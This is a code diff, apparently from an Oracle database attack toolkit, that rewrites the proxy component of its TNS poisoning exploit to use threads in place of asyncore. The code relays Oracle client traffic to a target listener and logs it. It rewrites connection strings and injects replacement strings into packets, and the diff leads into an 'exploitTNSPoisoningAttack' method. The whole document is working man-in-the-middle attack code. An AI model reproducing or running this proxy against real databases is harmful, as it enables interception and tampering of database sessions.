@@ -1,73 +1,112 @@
 #!/usr/bin/python
 # -*- coding: utf-8 -*-
 
-import logging, socket, asyncore, re
+import logging, socket, re
 from threading import Thread
 from time import sleep
 from Tnscmd import Tnscmd
 from Utils import checkOptionsGivenByTheUser
 from Constants import *
 
-class forwarder(asyncore.dispatcher):
+class TnsProxy():
 	'''
+	Local TCP proxy: Oracle client <--> this proxy <--> target listener.
 	From http://seclists.org/fulldisclosure/2012/Apr/204
-	'''
-	def __init__(self, ip, port, args, connectionString, replaceStr, backlog=5):
-		self.args=args
-		asyncore.dispatcher.__init__(self)
-		self.remoteip=self.args['server']
-		self.remoteport=self.args['port']
-		self.create_socket(socket.AF_INET,socket.SOCK_STREAM)
-		self.set_reuse_addr()
-		self.bind((ip,port))
-		self.listen(backlog)
-		self.connectionString = connectionString
-		self.replaceStr = replaceStr
-
-	def handle_accept(self):
-		'''
-		Called on listening channels (passive openers) when a connection can be established with a new remote endpoint that has issued a connect() call for the local endpoint.
-		'''
-		conn, addr = self.accept()
-		sender(receiver(conn, self.args, self.connectionString, self.replaceStr), self.args)
-
-class receiver(asyncore.dispatcher):
-	'''
-	From http://seclists.org/fulldisclosure/2012/Apr/204
+	Uses threads instead of asyncore (removed in Python 3.12)
 	'''
 	GOOD_CONNECTION_STRING_TNSPOISON = "(DESCRIPTION=(CONNECT_DATA=(SERVICE_NAME={0})(CID=(PROGRAM=sqlplus@pc)(HOST=pc)(USER=pc)))(ADDRESS=(PROTOCOL=TCP)(HOST={1})(PORT={2})))"#{0} SID, {1} TARGET, {2} port
-	
-	def __init__(self, conn, args, connectionString, replaceStr):
-		self.peerIP, self.peerPort = conn.getpeername()
-		asyncore.dispatcher.__init__(self,conn)
-		self.from_remote_buffer=b''
-		self.to_remote_buffer=b''
-		self.sender=None
-		self.nbRcvd = 0
-		self.nbSent = 0
+
+	def __init__(self, ip, port, args, connectionString, replaceStr, backlog=5):
 		self.args=args
 		self.connectionString = connectionString
 		self.replaceStr = replaceStr
+		self.listeningSocket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+		self.listeningSocket.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+		self.listeningSocket.bind((ip,port))
+		self.listeningSocket.listen(backlog)
 
-	def handle_connect(self):
+	def serveForever(self):
 		'''
-		Called when the active opener’s socket actually makes a connection.
+		Accept connections. Each client connection is managed in a new thread
 		'''
-		pass
+		while True:
+			conn, addr = self.listeningSocket.accept()
+			Thread(target=self.__handleClient__, args=(conn,), daemon=True).start()
 
-	def handle_read(self):
+	def __handleClient__(self, client):
 		'''
-		Called when the asynchronous loop detects that a read() call on the channel’s socket will succeed.
+		Connect to the target and forward data in both directions until one side closes
 		'''
-		userConnectionString, newConnectionString, printableData = "", "", ""
-		read = self.recv(4096)
+		peerIP, peerPort = client.getpeername()
+		try:
+			remote = socket.create_connection((self.args['server'], self.args['port']))
+		except OSError as e:
+			logging.error("Impossible to connect to {0}:{1}: {2}".format(self.args['server'], self.args['port'], e))
+			client.close()
+			return
+		Thread(target=self.__clientToRemote__, args=(client, remote, peerIP, peerPort), daemon=True).start()
+		self.__remoteToClient__(remote, client, peerIP, peerPort)
+
+	def __closeBoth__(self, s1, s2):
+		'''
+		shutdown() unblocks the recv() of the other thread
+		'''
+		for s in (s1, s2):
+			try: s.shutdown(socket.SHUT_RDWR)
+			except OSError: pass
+			s.close()
+
+	def __clientToRemote__(self, client, remote, peerIP, peerPort):
+		'''
+		Data sent by the Oracle client: modified if needed, printed and sent to the target
+		'''
+		nbRcvd = 0
+		try:
+			while True:
+				read = client.recv(4096)
+				if not read: break
+				read = self.__alterClientData__(read, nbRcvd)
+				nbRcvd += 1
+				if self.args['no-color'] == True :
+					printableData = repr(read)
+				else :
+					printableData = self.args['print'].getColoredString(repr(read), 'green')
+				self.args['print'].printRaw("[{0}|{1}:{2}-->] {3}".format(str(nbRcvd).zfill(4), peerIP, peerPort, printableData))
+				remote.sendall(read)
+		except OSError: pass
+		finally:
+			self.__closeBoth__(client, remote)
+
+	def __remoteToClient__(self, remote, client, peerIP, peerPort):
+		'''
+		Data sent by the target: printed and sent to the Oracle client
+		'''
+		nbSent = 0
+		try:
+			while True:
+				read = remote.recv(4096)
+				if not read: break
+				if self.args['no-color'] == True : printableData = repr(read)
+				else : printableData = self.args['print'].getColoredString(repr(read), 'blue')
+				self.args['print'].printRaw("[{0}|{1}:{2}<--] {3}".format(str(nbSent).zfill(4), peerIP, peerPort, printableData))
+				client.sendall(read)
+				nbSent += 1
+		except OSError: pass
+		finally:
+			self.__closeBoth__(client, remote)
+
+	def __alterClientData__(self, read, nbRcvd):
+		'''
+		Replace a string (--replace) and the connection string in the first packet when SID length >= 9
+		'''
+		userConnectionString, newConnectionString = "", ""
 		if self.replaceStr != [None, None]:
 			if self.replaceStr[0] in read:
 				logging.debug('{0} is in the packet received. This string is replacing by {1}'.format(repr(self.replaceStr[0]), repr(self.replaceStr[1])))
 				read = read.replace(self.replaceStr[0], self.replaceStr[1])
 			else:
 				logging.debug('Your string {0} is not in the packet received.'.format(repr(self.replaceStr[0])))
-		if self.nbRcvd == 0 and len(self.args['sid']) in [9,10,11,12]:
+		if nbRcvd == 0 and len(self.args['sid']) in [9,10,11,12]:
 			logging.debug('SID >= 9. Consequently, we need modify the Connection String in the first packet of a communication.')
 			searchCS = re.search(r'\(DESCRIPTION(.*)\)$',read)
 			if searchCS == None:
@@ -84,85 +123,7 @@ class receiver(asyncore.dispatcher):
 				logging.debug('The following connection string will be used: {0}'.format(newConnectionString))
 				read = read.replace(userConnectionString, newConnectionString.ljust(len(userConnectionString),' '))
 				logging.debug('New connection string used: {0}'.format(repr(newConnectionString)))
-		self.from_remote_buffer += read
-		self.nbRcvd += 1
-		if self.args['no-color'] == True :
-			printableData = repr(read)
-		else :
-			printableData = self.args['print'].getColoredString(repr(read), 'green')
-		self.args['print'].printRaw("[{0}|{1}:{2}-->] {3}".format(str(self.nbRcvd).zfill(4), self.peerIP, self.peerPort, printableData))
-		
-
-	def writable(self):
-		'''
-		Called each time around the asynchronous loop to determine whether a channel’s socket should be added to the list on which write events can occur.
-		'''
-		return (len(self.to_remote_buffer) > 0)
-
-	def handle_write(self):
-		'''
-		Called when the asynchronous loop detects that a writable socket can be written.
-		'''
-		sent = self.send(self.to_remote_buffer) #Send data to the remote end-point of the socket.
-		printableData = ""
-		if self.args['no-color'] == True : printableData = repr(self.to_remote_buffer)
-		else : printableData = self.args['print'].getColoredString(repr(self.to_remote_buffer), 'blue')
-		self.args['print'].printRaw("[{0}|{1}:{2}<--] {3}".format(str(self.nbSent).zfill(4), self.peerIP, self.peerPort, printableData))
-		self.to_remote_buffer = self.to_remote_buffer[sent:]
-		self.nbSent += 1
-
-	def handle_close(self):
-		'''
-		Called when the socket is closed.
-		'''
-		self.close()
-		if self.sender:
-			self.sender.close()
-
-class sender(asyncore.dispatcher):
-	'''
-	From http://seclists.org/fulldisclosure/2012/Apr/204
-	'''
-	def __init__(self, receiver, args):
-		self.args=args
-		asyncore.dispatcher.__init__(self)
-		self.receiver=receiver
-		receiver.sender=self
-		self.create_socket(socket.AF_INET, socket.SOCK_STREAM)
-		self.connect((self.args['server'], self.args['port']))
-
-	def handle_connect(self):
-		'''
-		Called when the active opener’s socket actually makes a connection.
-		'''
-		pass
-
-	def handle_read(self):
-		'''
-		Called when the asynchronous loop detects that a read() call on the channel’s socket will succeed.
-		'''
-		read = self.recv(4096)
-		self.receiver.to_remote_buffer += read
-
-	def writable(self):
-		'''
-		Called each time around the asynchronous loop to determine whether a channel’s socket should be added to the list on which write events can occur.
-		'''
-		return (len(self.receiver.from_remote_buffer) > 0)
-
-	def handle_write(self):
-		'''
-		Called when the asynchronous loop detects that a writable socket can be written.
-		'''
-		sent = self.send(self.receiver.from_remote_buffer) #Send data to the remote end-point of the socket.
-		self.receiver.from_remote_buffer = self.receiver.from_remote_buffer[sent:]
-
-	def handle_close(self):
-		'''
-		Called when the socket is closed.
-		'''
-		self.close()
-		self.receiver.close()
+		return read
 
 class Tnspoison (Tnscmd):
 	'''
@@ -302,8 +263,7 @@ class Tnspoison (Tnscmd):
 		'''
 		'''
 		logging.debug("The local proxy will listening on {0}:{1} and it will redirecto traffic to {2}:{3}".format(localIp, localPort, self.args['server'], self.args['port']))
-		forwarder(ip=localIp, port=localPort, args=self.args, connectionString=connectionString, replaceStr=replaceStr)
-		asyncore.loop()
+		TnsProxy(ip=localIp, port=localPort, args=self.args, connectionString=connectionString, replaceStr=replaceStr).serveForever()
 		
 	
 	def exploitTNSPoisoningAttack (self, checkOnly=False):
